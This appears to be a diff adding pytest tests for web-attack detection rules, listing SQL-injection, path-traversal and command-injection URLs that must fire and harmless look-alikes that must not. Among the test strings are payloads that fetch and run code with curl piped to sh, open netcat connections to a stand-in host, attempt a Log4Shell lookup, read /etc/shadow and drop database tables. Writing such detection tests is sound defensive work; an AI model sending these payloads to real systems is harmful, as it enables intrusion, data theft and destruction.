@@ -313,3 +313,106 @@ def test_the_hash_names_the_exact_rules(tmp_path):
     assert load_rules(path).sha256 == RULES.sha256  # a Windows checkout is the same file
     path.write_bytes(RULES_PATH.read_bytes() + b"# changed\n")
     assert load_rules(path).sha256 != RULES.sha256
+
+
+# ---- web patterns: what must fire and what must not --------------------------------------------
+
+ATTACKS = {
+    "web-sql-injection": [
+        "/p?id=1 union select 1,2",
+        "/p?id=1 union all select null",
+        "/p?id=1 UNION DISTINCT SELECT 1",
+        "/p?id=1/**/union/**/select/**/1",
+        "/p?id=-1 union(select 1)",
+        "/p?id=1 union\nselect 1",
+        "/p?id=1 union/*!50000 select*/ 1",
+        "/p?id=1 union--x\nselect 1",
+        "/p?id=1' or '1'='1",
+        "/p?id=1' and 1=1",
+        "/p?id=1 and sleep(5)",
+        "/p?id=benchmark(1000000,md5(1))",
+        "/p?id=1;select pg_sleep(5)",
+        "/p?t=information_schema.tables",
+        "/p?t=information_schema . `columns`",
+        "/p?id=1;drop table users",
+        "/p?id=1; DELETE FROM users",
+        "/p?id=1;insert into users values(1)",
+        "/p?id=1;update users set admin=1",
+        "/p?id=1;drop/**/table users",
+    ],
+    "web-path-traversal": [
+        "/img?f=../../../../etc/hosts",
+        "/f?p=/etc/passwd",
+        "/f?p=/etc/shadow&x=1",
+        "/f?p=..\\..\\windows\\win.ini",
+    ],
+    "web-command-injection": [
+        "/ping?h=1.1.1.1;id",
+        "/ping?h=1.1.1.1|id",
+        "/ping?h=1.1.1.1 | whoami",
+        "/x?a=`id`",
+        "/x?a=$(id)",
+        "/x?a=1&&uname -a",
+        "/x?a=;cat /etc/hosts",
+        "/x?a=|cat${IFS}/tmp/a",
+        "/x?a=;cat</tmp/a",
+        "/x?a=;wget http://203.0.113.9/x",
+        "/x?a=1|curl -s 203.0.113.9|sh",
+        "/x?a=;nc 203.0.113.9 4444",
+        "/x?a=;ping -c 5 203.0.113.9",
+        "/x?a=;bash -i",
+        "/x?a=;id;",
+        "/x?a=${jndi:ldap://203.0.113.9/a}",
+        "/shell.php?cmd=id",
+        "/shell.php?cmd=cat /etc/hosts",
+    ],
+}
+HARMLESS = [
+    "/blog/how-to-union-of-two-select-lists",
+    "/news/student-union-to-select-new-president",
+    "/search?q=select a union representative",
+    "/wiki/Benchmark (computing)",
+    "/docs/postgres/information_schema.html",
+    "/docs/information_schema",
+    "/status;update page",
+    "/shop;id=5",
+    "/list?sort=name|id-asc",
+    "/list?tags=dog|cat",
+    "/list?tags=dog|cat|bird",
+    "/jobs?skills=ping|curl|wget",
+    "/shop?q=cat; food",
+    "/a|b",
+    "/run?cmd=status",
+    "/run?cmd=id-card",
+    "/blog/etc/passwd-explained",
+    "/docs/etc/password-policy",
+    "/p?sort=price;asc",
+    "/a/../b",
+    "/search?q=it's a trap",
+    "/basket;insert-coin",
+    "/files/win.ini-guide.html",
+]
+
+
+@pytest.mark.parametrize(("rule", "url"), [(r, u) for r, urls in ATTACKS.items() for u in urls])
+def test_known_web_attacks_fire(rule, url):
+    assert rule in fired([web(url)], WEB)
+
+
+@pytest.mark.parametrize("url", HARMLESS)
+def test_harmless_addresses_stay_silent(url):
+    assert fired([web(url)], WEB) == set()
+
+
+@pytest.mark.parametrize(
+    "unit",
+    ["union ", "union/*!", "union/*!*/", "/**/", "' ", "'or ", ";", "; ", "|", "../", "cat ", "a",
+     "union(", "--\n", ";update x ", "information_schema ", "sleep ", "`", "$("],
+)  # fmt: skip
+def test_hostile_text_cannot_slow_the_rules_down(unit):
+    import time
+
+    url = "/p?x=union" + unit * (64_000 // len(unit))
+    started = time.perf_counter()
+    fired([web(url)], WEB)
+    assert time.perf_counter() - started < 2
